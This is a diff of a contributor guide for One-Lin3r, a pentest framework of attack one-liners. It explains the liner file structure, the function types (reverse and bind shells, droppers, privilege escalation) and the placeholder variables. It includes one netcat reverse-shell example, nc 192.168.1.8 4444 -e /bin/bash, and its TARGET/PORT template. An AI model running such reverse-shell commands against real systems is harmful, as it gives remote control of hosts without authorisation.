@@ -1,26 +1,47 @@
-The first thing you need to know is any ".liner" file added in "Core/payloads" directory the framework will read it in the next launch or in the next database reload/refresh.
+Any python file inside "one_lin3r/core/liners" directory the framework will read it in the next launch, the next database reload/refresh or generally in the next build.
 
-**An example of how the liner files should be can be [found here](https://github.com/D4Vinci/One-Lin3r/blob/master/Core/payloads/example).**
+**An example of how the liners files must be looking can be [found here](https://github.com/D4Vinci/One-Lin3r/blob/master/one_lin3r/core/liners/example).**
 
-## Now let's say some details about this files:
-**These files are made in config files shape so it has to have the main sections with the same name and consider the letters case in everywhere.**
+## Now let's say some details about these liners files:
+- The liners files are written as a python module, once the framework is started it imports them all.
+- Every python file name unique and by that I mean it must have more details for example if it's a reverse shell don't set its name as `reverse_shell.py`, no you must include more details like if it's using SSL for tunneling the connection then its name should be `reverse_shell_ssl.py` and so on. This step is important if you want users to find your liner and start using it.
+- The search command is depending on (The liner name+author name+function) so the liner name is the most important part, so take care of it.
+- When you adding your liner if its type is not included in the created folders, create a new folder inside liners folder and create `__init__.py` file inside it then copy your liner to it.
 
-### The first section [Info]
-+ This section should have two variables (Author and Description)
-  * **Author** is the name of the person added this liner and it will be displayed everywhere as you notice.
-  * **Description** is a brief description of how the payload works without explaining a lot of details (As-Short-As-Possible).
+### Now let's talk about python file structure
+```
+class info:
+    author      = ""
+    description = ""
+    function    = ""
+    liner       = ""
+```
+- Inside any python file, created in the liners folder, there must be this class containing these four variables of string type and it's described as following:
+  1. `author` is the variable containing your name, of course, you write it as you want :wink:
+  2. `description` is the variable containing a brief description of how the liner works without explaining a lot anyway, it will appear only if someone used the `info` command
+  3. `function` is the variable containing all the functions that this liner generally can do and you are free to type any function except if some liners of this type already exist then you have to use the same function. Example: if this liner does a reverse shell and there's already a "Reverse shell" function type, use the "Reverse shell" function as no need to invent a new type obviously. :laughing: 
+    + The functions used until the moment writing this wiki are:
+      + reverse shell
+      + bind shell
+      + Dropper
+      + Loader
+      + Nmap script
+      + PrivEsc       (Privilege escalation)
+      + Execute
 
-### The second section [Payload]
-+ This section is too important it will have two variables too (Type and Payload)
-  * **Type** can carry one of these three values only because it will say to the framework how the payload should be formatted
-     * **Reverser** Means this payload will take IP and port only from the user as a single input as you will see after a while and this will be used to connect to of course!
-     * **Dropper** Means this payload will take a direct download URL from the user as a single input as you will see after a while.
-     * **Other** Means this payload will not take any input from the user and the payload will be printed as it is .*(Or you can type anything and will be treated the same)*
-  
-  * **Payload** obviously will carry your payload or your one-liner but notice that if **Type** variable value is:
-     * **Reverser** Then your payload should have {ip} in the place where the ip should be and {port} in the place where the port should be.
-     * **Dropper** Then your payload should have an empty {} in the place where the URL should be.
+  4. `liner` this is the most important guy. Here you put your one-liner and all the things that need to get changed you put it all upper case, and these things are called variables in this framework as you may notice. For example, if this liner needs an IP then put the variable "TARGET" in its place and framework will replace it automatically with the wanted IP when someone uses your liner. So, for example, this liner `nc 192.168.1.8 4444 -e /bin/bash` will become `nc TARGET PORT -e /bin/bash` and if anyone typed `set target 192.168.1.8` then `set port 4444` and used this liner then he will get the first line.
+    + The variables in the framework by default are:
+      + TARGET
+      + PORT
+      + URL
+      + COMMAND
+      + FILE_PATH
+      + USERNAME
+      + PASSWORD
+    + Most important thing when you add your liner is to escape anything may interfere with the framework, mostly it's the same thing you would think of when you make a string variable.
+    + Note that any variable in the liner that's not in the variables list only needs to be set in the framework.
+    + Finally, any word with all uppercase letters can be considered as a variable.
 
-**Now your liner file is ready to be used, you can place it in the folder you see it suits it the best or you can create a new folder and place it in but remember it should be inside payloads folder.**
-**And if want to help me and add your name to the framework send me the liner file as a Pull Request and it will be added**
-### Happy hunting and see you later ^^
+### Now you can just send me a pull request with your liner and I will add it to the framework and the pypi package, of course, so anyone uses the framework will know you too :wink: 
+
+Now that's all the things you might need while typing your liner if there's anything that's not clear or there's any mistake, feel free to contact me and goodbye.
